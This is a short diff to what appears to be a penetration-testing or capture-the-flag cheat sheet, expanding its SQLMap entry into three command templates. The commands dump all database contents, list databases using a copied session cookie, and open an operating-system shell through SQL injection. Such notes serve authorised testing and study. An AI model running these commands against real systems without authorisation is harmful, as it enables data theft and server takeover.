@@ -175,8 +175,10 @@
 
 # Databases
 
-+ SQLMap, `sqlmap -r <file from burpsuite> --tamper=space2comment --dump-all --dbms sqlite
-
++ SQLMap:
+  + `sqlmap -r <file from burpsuite> --tamper=space2comment --dump-all --dbms sqlite
+  + `sqlmap -u “<URL to attack>” --cookie=<”cookie copied”> --dbs`
+  +  `sqlmap -u “<URL to attack>” --cookie=<””> --os-shell`
 
 # Metasploit
 
